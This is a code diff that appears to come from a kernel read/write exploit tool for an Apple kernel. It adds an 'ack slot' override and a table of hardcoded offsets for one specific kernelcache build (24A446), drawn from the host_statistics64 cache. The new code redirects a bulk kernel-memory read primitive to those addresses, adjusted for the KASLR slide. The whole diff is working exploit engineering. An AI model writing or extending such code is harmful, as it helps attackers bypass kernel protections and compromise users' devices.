@@ -125,6 +125,20 @@ _Static_assert(HOST_EXTMOD_INFO64_COUNT == 0x0c,
 static uint32_t gProbeSinkLow;
 static uint32_t gProbeSinkHigh;
 static int gProbeReadMode;
+static int gProbeAckSlot;
+
+void krw_probe_override_ack_slot(int index)
+{
+    gProbeAckSlot = (index >= 0 && index <= 10) ? index : 0;
+}
+
+// Static low words stored in the host_statistics64 cache table of the exact
+// 24A446 kernelcache (offset 0x18 of each 0x28 record). Slot i's backing store
+// is value + 0x7004000 (+ slide).
+static const uint64_t kProbeStatsSlotPointer[11] = {
+    0,          0x3d76650, 0x3d767f0, 0x3d76820, 0x3d76838,
+    0x3d76874,  0x3d768b0, 0x3d768ec, 0x3d76900, 0x3d76930, 0x3d76998,
+};
 static BOOL gPrimeOnlyFromArguments;
 
 void krw_probe_override_read_mode(int mode)
@@ -3975,6 +3989,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     uint64_t originalData = 0;
     uint64_t ackControl = 0;
     uint64_t ackOriginalData = 0;
+    uint64_t ackControlBase = _profile->bulkReadAckControlBase;
+    uint64_t ackDataBase = _profile->bulkReadAckDataBase;
+    if (gProbeAckSlot > 0 && _profile->hostVMInfo64ControlBase) {
+        ackControlBase = _profile->hostVMInfo64ControlBase - 0x28 +
+            (uint64_t)gProbeAckSlot * 0x28;
+        ackDataBase = kProbeStatsSlotPointer[gProbeAckSlot] + 0x7004000;
+    }
     uint64_t primaryPointerField = 0;
     uint64_t imageEnd = 0;
     uint64_t originalEnd = 0;
@@ -3999,9 +4020,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                self.slide, &control) ||
         __builtin_add_overflow(_profile->bulkReadDataBase,
                                self.slide, &originalData) ||
-        __builtin_add_overflow(_profile->bulkReadAckControlBase,
+        __builtin_add_overflow(ackControlBase,
                                self.slide, &ackControl) ||
-        __builtin_add_overflow(_profile->bulkReadAckDataBase,
+        __builtin_add_overflow(ackDataBase,
                                self.slide, &ackOriginalData) ||
         __builtin_add_overflow(control, 0x18ULL, &primaryPointerField) ||
         __builtin_add_overflow(self.runtimeKernelBase, _profile->imageSize,
